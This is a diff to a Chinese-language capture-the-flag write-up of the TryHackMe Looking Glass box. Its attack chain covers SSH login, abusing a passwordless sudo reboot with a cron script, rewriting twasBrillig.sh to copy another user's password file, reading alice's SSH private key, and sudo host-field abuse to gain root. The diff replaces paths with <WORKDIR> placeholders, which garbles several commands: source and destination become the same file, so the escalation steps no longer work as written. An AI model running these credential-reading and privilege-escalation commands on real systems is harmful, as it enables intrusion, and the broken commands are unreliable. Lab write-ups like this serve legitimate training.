@@ -11,19 +11,19 @@ attack_chain:
 - Jabberwocky 诗: 'PatientlyCountTumblingHowever'
 - ssh jabberwock@13547 登录
 - sudo -l 看到 /sbin/reboot 无密码
-- cat /etc/crontab 看到 @reboot tweedledum bash /home/jabberwock/twasBrillig.sh
-- twasBrillig.sh 内容：wall $(cat /home/tweedledum/poem.txt)
+- cat /etc/crontab 看到 @reboot tweedledum bash <WORKDIR>/twasBrillig.sh
+- twasBrillig.sh 内容：wall $(cat <WORKDIR>/poem.txt)
 - sudo reboot → reboot 后 wall 触发
-- 注入 wall $(cat /home/tweedledum/humptydumpty.txt > /home/jabberwock/humptydumpty.txt)
+- 注入 wall $(cat <WORKDIR>/humptydumpty.txt > <WORKDIR>/humptydumpty.txt)
 - 获得 humptydumpty 密码 (the password is ***************)
 - su humptydumpty 切换
 - ls -l /home/alice → drwx--x--x 6 alice alice
-- cat /home/alice/.ssh/id_rsa 读 SSH 私钥
+- cat <WORKDIR>/.ssh/id_rsa 读 SSH 私钥
 - ssh -i id_rsa alice@10.10.225.183
 - /etc/sudoers.d/alice: alice ssalg-gnikool = (root) NOPASSWD: /bin/bash
 - sudo -h ssalg-gnikool /bin/bash (host 部分)
 - 获取 root
-key_payload: wall $(cat /home/tweedledum/poem.txt)  # 注入点
+key_payload: wall $(cat <WORKDIR>/poem.txt)  # 注入点
 one_liner: TryHackMe Looking Glass：5000 SSH 端口二分爆破 + Jabberwocky 诗 + sudo reboot 提权到 humptydumpty + alice SSH 私钥 + host sudo 越权。
 lesson: 真实 Linux box 中 wall 命令注入是经典 sudo reboot 提权路径；sudo -h host NOPASSWD 越权也常被忽视。
 quality: medium
@@ -60,16 +60,16 @@ jabberwock@looking-glass:~$ sudo -l
 # (root) NOPASSWD: /sbin/reboot
 
 # /etc/crontab
-@reboot tweedledum bash /home/jabberwock/twasBrillig.sh
+@reboot tweedledum bash <WORKDIR>/twasBrillig.sh
 
 # twasBrillig.sh
-wall $(cat /home/tweedledum/poem.txt)
+wall $(cat <WORKDIR>/poem.txt)
 ```
 
 ## 4. wall 命令注入
 ```bash
 # 改写 twasBrillig.sh
-wall $(cat /home/tweedledum/humptydumpty.txt > /home/jabberwock/humptydumpty.txt; cat /home/tweedledum/poem.txt > /home/jabberwock/tweedledum_poem.txt)
+wall $(cat <WORKDIR>/humptydumpty.txt > <WORKDIR>/humptydumpty.txt; cat <WORKDIR>/poem.txt > <WORKDIR>/tweedledum_poem.txt)
 # sudo reboot
 # 触发 wall → 拿到 humptydumpty 密码
 ```
